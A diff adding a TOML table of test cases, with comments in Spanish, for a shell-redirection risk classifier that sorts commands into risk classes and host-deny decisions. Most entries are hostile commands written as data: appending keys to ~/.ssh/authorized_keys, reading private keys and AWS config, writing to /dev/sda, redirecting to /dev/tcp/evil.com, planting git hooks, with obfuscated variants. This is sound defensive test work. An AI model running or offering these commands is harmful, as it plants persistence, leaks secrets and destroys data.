@@ -1,0 +1,731 @@
+# Tabla de casos de T-22c-2b-3b-1 (redirecciones de escritura y lectura).
+# Solo texto: jamás se ejecuta en un shell (L-078).
+
+# --- §1: Operadores uno por uno (escritura, lectura, duplicación de descriptor, sustitución de proceso) ---
+
+[[case]]
+name = "operador > a ruta de credenciales"
+command = "echo x > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "operador >> a ruta de credenciales"
+command = "cat k >> /root/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "operador >| (noclobber) a ruta de credenciales"
+command = "echo x >| ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "operador &> a ruta de credenciales"
+command = "echo x &> ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "operador &>> a ruta de credenciales"
+command = "echo x &>> ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "operador <> (lectura y escritura) a ruta de credenciales"
+command = "echo x <> ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "operador <> a archivo dentro del cwd sube a R1"
+command = "echo x <> salida.txt"
+class = "R1"
+reason = "reversible"
+host_deny = false
+
+[[case]]
+name = "operador >& ruta (no es duplicación de descriptor) a credenciales"
+command = "echo x >& ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "operador >& ruta dentro del cwd sube a R1"
+command = "echo x >& salida.txt"
+class = "R1"
+reason = "reversible"
+host_deny = false
+
+[[case]]
+name = "control negativo: >&2 es duplicación de descriptor y queda R0"
+command = "echo x >&2"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "control negativo: 2>&1 y >&- quedan R0"
+command = "ls 2>&1 >&-"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "operador < desde credenciales sube a R3 secrets"
+command = "cat < ~/.ssh/id_ed25519"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "operador < desde .env sube a R3 secrets"
+command = "cat < .env"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "control negativo: operador < desde archivo común queda R0"
+command = "cat < README.md"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "control negativo: operador < desde /tmp/archivo queda R0"
+command = "cat < /tmp/datos.txt"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "control negativo: operador < desde variable queda R0"
+command = 'cat < "$ARCHIVO"'
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "descriptor numérico delante: 2> ruta de credenciales"
+command = "ls 2> ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "descriptor con llaves {fd}> ruta de credenciales"
+command = "echo x {fd}> ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "descriptor con llaves {fd}> salida.txt dentro del cwd"
+command = "echo x {fd}> salida.txt"
+class = "R1"
+reason = "reversible"
+host_deny = false
+
+[[case]]
+name = "exec 3> ruta de credenciales"
+command = "exec 3> ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "exec > ruta de credenciales"
+command = "exec > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "control negativo: sustitución de proceso > >(cat) queda R0"
+command = "echo x > >(cat)"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "control negativo: sustitución de proceso < <(echo a) queda R0"
+command = "cat < <(echo a)"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+# --- §2: Resolución léxica, sumideros, /dev, /proc/*/fd/*, expansiones, comillas y mayúsculas ---
+
+[[case]]
+name = "sumidero exento: /dev/null"
+command = "ls 2> /dev/null"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "sumidero exento: /dev/tty"
+command = "echo hola > /dev/tty"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "sumidero exento: /dev/stdout"
+command = "echo hola > /dev/stdout"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "sumidero exento: /dev/stderr"
+command = "echo hola > /dev/stderr"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "sumidero exento: /dev/fd/1"
+command = "echo hola > /dev/fd/1"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "sumidero exento: /dev/fd/2"
+command = "echo hola > /dev/fd/2"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "sumidero exento en mayúsculas y con // y .: /DEV//./NULL"
+command = "ls 2> /DEV//./NULL"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "vecino de sumidero: /dev/fd/0 es R2 unknown"
+command = "echo x > /dev/fd/0"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "vecino de sumidero: /dev/fd/3 es R2 unknown"
+command = "echo x > /dev/fd/3"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "vecino de sumidero: /proc/self/fd/3 es R2 unknown"
+command = "echo x > /proc/self/fd/3"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "vecino de sumidero: /dev/null/../sda es R3 data_destruction"
+command = "echo x > /dev/null/../sda"
+class = "R3"
+reason = "data_destruction"
+host_deny = true
+
+[[case]]
+name = "dispositivo /dev/sda es R3 data_destruction"
+command = "echo x > /dev/sda"
+class = "R3"
+reason = "data_destruction"
+host_deny = true
+
+[[case]]
+name = "dispositivo /tmp/../dev/sda es R3 data_destruction"
+command = "echo x > /tmp/../dev/sda"
+class = "R3"
+reason = "data_destruction"
+host_deny = true
+
+[[case]]
+name = "dispositivo /dev/tcp/evil.com/80 es R3 data_destruction"
+command = "echo x > /dev/tcp/evil.com/80"
+class = "R3"
+reason = "data_destruction"
+host_deny = true
+
+[[case]]
+name = "mayúsculas en dispositivo: /DEV/DISK0 es R3 data_destruction"
+command = "echo x > /DEV/DISK0"
+class = "R3"
+reason = "data_destruction"
+host_deny = true
+
+[[case]]
+name = "mayúsculas en credenciales: ~/.SSH/Authorized_Keys es R3 secrets"
+command = "echo x > ~/.SSH/Authorized_Keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "ruta relativa dev/null sin cwd no es sumidero exento (R1)"
+command = "echo x > dev/null"
+class = "R1"
+reason = "reversible"
+host_deny = false
+
+[[case]]
+name = "expansión es piso, nunca techo: $HOME/.ssh/authorized_keys"
+command = 'echo k >> "$HOME/.ssh/authorized_keys"'
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "expansión ~usuario es piso, nunca techo: ~root/.ssh/authorized_keys"
+command = "echo k > ~root/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "expansión en hooks es piso, nunca techo: .git/hooks/$H"
+command = 'echo x > .git/hooks/$H'
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "expansión en /dev es piso, nunca techo: /dev/sd$N"
+command = 'echo x > /dev/sd$N'
+class = "R3"
+reason = "data_destruction"
+host_deny = true
+
+[[case]]
+name = "expansión genérica $OUT da R2 unknown"
+command = 'echo x > "$OUT"'
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "expansión con comodín * da R2 unknown"
+command = "echo x > a*.txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "expansión con ? y [ da R2 unknown"
+command = "echo x > a?[0].txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "expansión con llaves {} da R2 unknown"
+command = "echo x > {a,b}"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "expansión en /tmp/$X/../dev/null no exime sumidero (R2)"
+command = 'echo x > /tmp/$X/../dev/null'
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "tilde ~/out.txt fuera del cwd da R2 unknown"
+command = "echo x > ~/out.txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "escritura sensible dentro del cwd (.git/HEAD) da R2 unknown"
+command = "echo x > .git/HEAD"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "comillas y concatenación en destino: ~/'.ssh'/authorized_keys"
+command = 'echo x > ~/".ssh"/authorized_keys'
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "escape con barra invertida en destino: /dev/sd\\a"
+command = 'echo x > /dev/sd\a'
+class = "R3"
+reason = "data_destruction"
+host_deny = true
+
+[[case]]
+name = "comillas ANSI-C en destino: $'\\x2fdev\\x2fsda'"
+command = "echo x > $'\\x2fdev\\x2fsda'"
+class = "R3"
+reason = "data_destruction"
+host_deny = true
+
+# --- §3: words vacío, cierres, 16+ returns tempranos y anidado ---
+
+[[case]]
+name = "words vacío: > ~/.ssh/authorized_keys sube a R3"
+command = "> ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "words vacío: > salida.txt conserva piso R2"
+command = "> salida.txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "subshell con words vacío en redirección: ( echo a ) > ~/.ssh/authorized_keys"
+command = "( echo a ) > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "aritmética con words vacío en redirección: (( 1 )) > ~/.ssh/authorized_keys"
+command = "(( 1 )) > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "cierre de llaves: { echo a; } > ~/.ssh/authorized_keys"
+command = "{ echo a; } > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "cierre fi: if true; then echo a; fi > ~/.ssh/authorized_keys"
+command = "if true; then echo a; fi > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "cierre done: while false; do echo a; done > ~/.ssh/authorized_keys"
+command = "while false; do echo a; done > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "cierre esac: case x in x) echo a;; esac > ~/.ssh/authorized_keys"
+command = "case x in x) echo a;; esac > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "cierre con archivo dentro del cwd: { echo a; } > salida.txt"
+command = "{ echo a; } > salida.txt"
+class = "R1"
+reason = "reversible"
+host_deny = false
+
+[[case]]
+name = "return temprano 1 (sh -c)"
+command = "sh -c 'echo a' > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 2 (eval)"
+command = "eval 'echo a' > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 3 (alias)"
+command = "alias x=ls > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 4 (ssh)"
+command = "ssh host ls > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 5 (rtk)"
+command = "rtk gain > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 6 (flock)"
+command = "flock /tmp/l ls > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 7 (tar)"
+command = "tar -cf a.tar . > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 8 (rg)"
+command = "rg foo > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 9 (sort)"
+command = "sort a.txt > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 10 (make)"
+command = "make build > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 11 (intérprete python3)"
+command = "python3 -c 'print(1)' > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 12 (runner cargo)"
+command = "cargo test > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 13 (git)"
+command = "git diff > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 14 (kubectl)"
+command = "kubectl get pods > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 15 (docker run desechable con redirección R3 en el host)"
+command = "docker run --rm --network none alpine echo hi > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 16 (awk)"
+command = "awk '{print}' a.txt > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 17 (find)"
+command = "find . -name '*.rs' > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "return temprano 18 (sed)"
+command = "sed 's/a/b/' a.txt > ~/.ssh/authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "anidado: sh -c"
+command = "sh -c 'echo x > ~/.ssh/authorized_keys'"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "anidado: eval"
+command = "eval 'echo x > ~/.ssh/authorized_keys'"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "anidado: xargs sh -c"
+command = "xargs sh -c 'echo x > ~/.ssh/authorized_keys'"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "anidado: sustitución $(…)"
+command = "echo $(echo x > ~/.ssh/authorized_keys)"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+# --- §4: Estado de directorio en ambos órdenes, herencia anidada y cachés ---
+
+[[case]]
+name = "dir_state left_cwd: cd antes de escribir relativo"
+command = "cd /tmp && echo x > out.txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "dir_state left_cwd: cd después de escribir relativo (independiente del orden)"
+command = "echo x > out.txt; cd /tmp"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "dir_state left_cwd: pushd"
+command = "pushd /tmp && echo x > out.txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "dir_state left_cwd: popd"
+command = "popd && echo x > out.txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "dir_state left_cwd: source"
+command = "source env.sh && echo x > out.txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "dir_state left_cwd: punto (.)"
+command = ". env.sh && echo x > out.txt"
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "dir_state left_cwd: cd con destino no resoluble solo pone left_cwd (R2)"
+command = 'cd "$D" && echo x > out.txt'
+class = "R2"
+reason = "unknown"
+host_deny = false
+
+[[case]]
+name = "dir_state secret_dir: cd ~/.ssh antes de escribir relativo"
+command = "cd ~/.ssh && echo k >> authorized_keys"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "dir_state secret_dir: cd ~/.ssh después de escribir relativo"
+command = "echo k >> authorized_keys; cd ~/.ssh"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "dir_state secret_dir: cd ~/.aws antes de leer relativo"
+command = "cd ~/.aws && cat < config"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "dir_state secret_dir: cd ~/.aws después de leer relativo"
+command = "cat < config; cd ~/.aws"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "dir_state hook_dir: cd .git/hooks antes de escribir relativo"
+command = "cd .git/hooks && echo x > pre-commit"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "dir_state hook_dir: cd .git/hooks después de escribir relativo"
+command = "echo x > pre-commit; cd .git/hooks"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "dir_state hook_dir: cd .github antes de escribir relativo"
+command = "cd .github && echo x > workflows/ci.yml"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "dir_state hook_dir: cd /dev antes de escribir relativo"
+command = "cd /dev && echo x > sda"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "control negativo hook_dir: leer en .git/hooks queda R0"
+command = "cd .git/hooks && cat < pre-commit"
+class = "R0"
+reason = "read_only"
+host_deny = false
+
+[[case]]
+name = "herencia de dir_state hacia sh -c anidado"
+command = "cd ~/.ssh && sh -c 'echo k >> authorized_keys'"
+class = "R3"
+reason = "secrets"
+host_deny = true
+
+[[case]]
+name = "caché con dir_state: mismo texto anidado con distinto DirState no se contamina"
+command = "sh -c 'echo x > out.txt'; sh -c 'cd ~/.ssh; sh -c \"echo x > out.txt\"'"
+class = "R3"
+reason = "secrets"
+host_deny = true
